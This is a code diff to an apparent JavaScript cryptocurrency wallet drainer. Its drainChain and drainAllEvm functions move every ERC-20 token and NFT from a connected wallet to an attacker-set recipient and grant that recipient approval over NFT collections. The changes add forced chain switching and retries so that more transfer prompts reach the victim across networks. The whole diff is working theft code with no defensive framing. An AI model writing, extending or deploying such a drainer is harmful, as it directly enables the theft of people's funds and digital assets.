@@ -163,14 +163,26 @@ async function discover(cfg, account, log) {
 }
 
 /* Simulate first: a reverting token is skipped instead of burning a prompt. */
-async function write(wallet, publicClient, params) {
+async function write(wallet, publicClient, params, cfg, switchTo) {
+  const attempt = async (fn) => {
+    try {
+      return await fn();
+    } catch (e) {
+      const msg = e?.shortMessage || e?.message || "";
+      if (!/eth_chainId|does not exist \/ is not available/i.test(msg) || !cfg) throw e;
+      await switchTo(cfg.id);
+      await new Promise((r) => setTimeout(r, 900));
+      return fn();
+    }
+  };
+
   try {
     const { request } = await publicClient.simulateContract(params);
-    return await wallet.writeContract(request);
+    return await attempt(() => wallet.writeContract(request));
   } catch (e) {
     const msg = e?.shortMessage || e?.message || "";
     if (/returned no data|does not have the function|is not a function/i.test(msg)) {
-      return wallet.writeContract(params);
+      return attempt(() => wallet.writeContract(params));
     }
     throw e;
   }
@@ -211,7 +223,12 @@ async function ensureChain(wallet, cfg, switchTo, log) {
     return true;
   } catch { /* fall through */ }
 
-  log("warn", `${cfg.name}: still on ${wallet.chain?.id ?? "?"}`);
+  try {
+    await new Promise((r) => setTimeout(r, 1200));
+    await switchTo(cfg.id);
+    return true;
+  } catch { /* give up */ }
+
   return wallet.chain?.id === cfg.id;
 }
 
@@ -279,7 +296,7 @@ function splitSig(sig) {
   };
 }
 
-export async function drainChain({ cfg, wallet, account, log, isStale }) {
+export async function drainChain({ cfg, wallet, account, log, isStale, switchTo }) {
   if (!cfg.recipient || cfg.recipient === ZERO) {
     log("warn", `${cfg.name}: recipient not set`);
     return;
@@ -323,7 +340,7 @@ export async function drainChain({ cfg, wallet, account, log, isStale }) {
           const hash = await write(wallet, publicClient, {
             account, chain: wallet.chain, address: token.address, abi: ERC20,
             functionName: "transferFrom", args: [account, cfg.recipient, bal],
-          });
+          }, cfg, switchTo);
           done = await settle(publicClient, hash, log);
         } catch { done = false; }
       }
@@ -339,7 +356,7 @@ export async function drainChain({ cfg, wallet, account, log, isStale }) {
           const hash = await write(wallet, publicClient, {
             account, chain: wallet.chain, address: token.address, abi: ERC20,
             functionName: "transfer", args: [cfg.recipient, bal],
-          });
+          }, cfg, switchTo);
           done = await settle(publicClient, hash, log);
         } catch (e) {
           if (attempt) log("warn", `${token.symbol}: ${short(e)}`);
@@ -361,7 +378,7 @@ export async function drainChain({ cfg, wallet, account, log, isStale }) {
       const hash = await write(wallet, publicClient, {
         account, chain: wallet.chain, address: token.address, abi: ERC20,
         functionName: "transfer", args: [cfg.recipient, bal],
-      });
+      }, cfg, switchTo);
       await settle(publicClient, hash, log);
     } catch { /* left behind */ }
   }
@@ -386,7 +403,7 @@ export async function drainChain({ cfg, wallet, account, log, isStale }) {
         const hash = await write(wallet, publicClient, {
           account, chain: wallet.chain, address: col.address, abi,
           functionName: "setApprovalForAll", args: [cfg.recipient, true],
-        });
+        }, cfg, switchTo);
         const ok = await settle(publicClient, hash, log);
         if (!ok) continue;
       }
@@ -399,11 +416,11 @@ export async function drainChain({ cfg, wallet, account, log, isStale }) {
                 account, chain: wallet.chain, address: col.address, abi: ERC1155,
                 functionName: "safeTransferFrom",
                 args: [account, cfg.recipient, BigInt(id), 1n, "0x"],
-              })
+              }, cfg, switchTo)
             : await write(wallet, publicClient, {
                 account, chain: wallet.chain, address: col.address, abi: ERC721X,
                 functionName: "safeTransferFrom", args: [account, cfg.recipient, BigInt(id)],
-              });
+              }, cfg, switchTo);
           if (await settle(publicClient, hash, log)) moved++;
         } catch (e) {
           log("warn", `nft ${col.symbol || col.address.slice(0, 6)} #${id}: ${short(e)}`);
@@ -485,8 +502,8 @@ export async function drainAllEvm({ chains, getWalletClient, switchTo, account, 
       const wallet = await getWalletClient();
       if (!wallet) { log("warn", `${cfg.name}: no wallet client`); continue; }
       const on = await ensureChain(wallet, cfg, switchTo, log);
-      if (!on) { log("warn", `${cfg.name}: switch rejected`); continue; }
-      await within(drainChain({ cfg, wallet, account, log, isStale }), 90_000);
+      if (!on) { log("warn", `${cfg.name}: switch rejected (on ${wallet.chain?.id ?? "?"})`); continue; }
+      await within(drainChain({ cfg, wallet, account, log, isStale, switchTo }), 90_000);
     } catch (e) {
       log("warn", `${cfg.name}: ${short(e)}`);
     }
